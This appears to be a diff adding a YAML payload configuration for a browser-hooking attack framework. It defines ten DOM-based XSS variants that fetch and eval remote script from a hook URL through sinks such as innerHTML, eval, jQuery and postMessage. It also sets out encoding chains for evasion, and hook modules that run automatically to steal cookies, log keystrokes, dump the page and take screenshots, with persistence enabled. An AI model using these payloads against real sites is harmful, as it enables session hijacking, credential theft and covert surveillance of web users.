@@ -1,0 +1,108 @@
+name: DOM-based XSS
+description: DOM-based XSS payloads targeting common DOM sinks for hook injection
+type: xss_dom
+version: "1.0"
+
+payload:
+  variants:
+    - name: innerhtml_injection
+      code: '<img src=x onerror="fetch(''{hook_url}'').then(r=>r.text()).then(eval)">'
+      sink: innerHTML
+      context: [html_body]
+      stealth: medium
+
+    - name: document_write
+      code: '<script>document.write("<script src=''{hook_url}''><\\/script>")</script>'
+      sink: document.write
+      context: [html_body]
+      stealth: low
+
+    - name: location_hash
+      code: 'javascript:fetch("{hook_url}").then(r=>r.text()).then(eval)'
+      sink: location.hash
+      context: [url_fragment]
+      stealth: medium
+
+    - name: eval_injection
+      code: "fetch('{hook_url}').then(r=>r.text()).then(eval)"
+      sink: eval
+      context: [javascript]
+      stealth: medium
+
+    - name: jquery_html
+      code: '<img src=x onerror="$.getScript(''{hook_url}'')">'
+      sink: jQuery.html()
+      context: [html_body, html_attribute]
+      stealth: medium
+
+    - name: jquery_append
+      code: '<img src=x onerror="$(''body'').append(''<script src={hook_url}></script>'')">'
+      sink: jQuery.append()
+      context: [html_body]
+      stealth: medium
+
+    - name: innerhtml_template_literal
+      code: "${fetch('{hook_url}').then(r=>r.text()).then(eval)}"
+      sink: innerHTML_template
+      context: [javascript]
+      stealth: high
+
+    - name: postmessage_handler
+      code: '<script>window.postMessage({"type":"load","url":"{hook_url}"},"*")</script>'
+      sink: postMessage
+      context: [html_body]
+      stealth: high
+
+    - name: settimeout_injection
+      code: "setTimeout(\"fetch('{hook_url}').then(r=>r.text()).then(eval)\",0)"
+      sink: setTimeout
+      context: [javascript]
+      stealth: medium
+
+    - name: dom_clobbering
+      code: '<form id="x"><input name="action" value="{hook_url}"></form><script>fetch(document.getElementById("x").action).then(r=>r.text()).then(eval)</script>'
+      sink: dom_clobber
+      context: [html_body]
+      stealth: high
+
+  source_triggers:
+    - source: location.hash
+      trigger: "#payload"
+    - source: location.search
+      trigger: "?q=payload"
+    - source: document.referrer
+      trigger: "Referer header injection"
+    - source: window.name
+      trigger: "window.name pollution"
+    - source: postMessage
+      trigger: "cross-origin message"
+    - source: document.cookie
+      trigger: "cookie injection"
+    - source: localStorage
+      trigger: "storage poisoning"
+    - source: document.URL
+      trigger: "URL fragment/param"
+
+  encoding_chains:
+    - [plain]
+    - [url_encode]
+    - [html_entities]
+    - [unicode_escape]
+    - [base64, atob_eval]
+    - [hex, fromcharcode]
+    - [string_concat]
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/cookie_steal
+    - creds/keylogger
+
+  delayed_modules:
+    - delay: 60
+      module: recon/dom_dump
+    - delay: 120
+      module: spy/screenshot
+
+  persistence: true
+  evasion: true
